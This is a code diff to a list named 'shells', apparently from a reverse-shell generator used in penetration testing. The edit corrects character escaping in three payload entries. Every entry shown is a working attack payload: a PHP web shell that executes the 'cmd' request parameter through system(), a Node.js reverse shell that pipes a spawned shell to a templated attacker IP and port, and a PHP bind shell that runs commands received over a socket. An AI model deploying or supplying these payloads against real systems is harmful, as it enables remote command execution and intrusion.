@@ -103,7 +103,7 @@ shells = [
     },
     {
         "name": "PHP cmd",
-        "command": '<html>\n<body>\n<form method="GET" name="<?php echo basename($_SERVER[\'PHP_SELF\']); ?>">\n<input type="TEXT" name="cmd" id="cmd" size="80">\n<input type="SUBMIT" value="Execute">\n<\/form>\n<pre>\n<?php\n    if(isset($_GET[\'cmd\']))\n    {\n        system($_GET[\'cmd\']);\n    }\n?>\n<\/pre>\n<\/body>\n<script>document.getElementById("cmd").focus();<\/script>\n<\/html>',
+        "command": '<html>\n<body>\n<form method="GET" name="<?php echo basename($_SERVER[\'PHP_SELF\']); ?>">\n<input type="TEXT" name="cmd" id="cmd" size="80">\n<input type="SUBMIT" value="Execute">\n</form>\n<pre>\n<?php\n    if(isset($_GET[\'cmd\']))\n    {\n        system($_GET[\'cmd\']);\n    }\n?>\n</pre>\n</body>\n<script>document.getElementById("cmd").focus();</script>\n</html>',
         "meta": ["linux", "windows", "mac"],
     },
     {
@@ -219,7 +219,7 @@ shells = [
     },
     {
         "name": "node.js #2",
-        "command": '(function(){\r\n    var net = require("net"),\r\n        cp = require("child_process"),\r\n        sh = cp.spawn("\{shell}", []);\r\n    var client = new net.Socket();\r\n    client.connect({port}, "{ip}", function(){\r\n        client.pipe(sh.stdin);\r\n        sh.stdout.pipe(client);\r\n        sh.stderr.pipe(client);\r\n    });\r\n    return \/a\/; \/\/ Prevents the Node.js application from crashing\r\n})();',
+        "command": '(function(){\r\n    var net = require("net"),\r\n        cp = require("child_process"),\r\n        sh = cp.spawn("{shell}", []);\r\n    var client = new net.Socket();\r\n    client.connect({port}, "{ip}", function(){\r\n        client.pipe(sh.stdin);\r\n        sh.stdout.pipe(client);\r\n        sh.stderr.pipe(client);\r\n    });\r\n    return /a/; // Prevents the Node.js application from crashing\r\n})();',
         "meta": ["linux", "mac", "windows"],
     },
     {
@@ -294,7 +294,7 @@ shells = [
     },
     {
         "name": "PHP Bind",
-        "command": 'php -r \'$s=socket_create(AF_INET,SOCK_STREAM,SOL_TCP);socket_bind($s,"0.0.0.0",{port});\socket_listen($s,1);$cl=socket_accept($s);while(1){if(!socket_write($cl,"$ ",2))exit;\$in=socket_read($cl,100);$cmd=popen("$in","r");while(!feof($cmd)){$m=fgetc($cmd);socket_write($cl,$m,strlen($m));}}\'',
+        "command": 'php -r \'$s=socket_create(AF_INET,SOCK_STREAM,SOL_TCP);socket_bind($s,"0.0.0.0",{port});socket_listen($s,1);$cl=socket_accept($s);while(1){if(!socket_write($cl,"$ ",2))exit;$in=socket_read($cl,100);$cmd=popen("$in","r");while(!feof($cmd)){$m=fgetc($cmd);socket_write($cl,$m,strlen($m));}}\'',
         "meta": ["bind", "mac", "linux", "windows"],
     },
     {
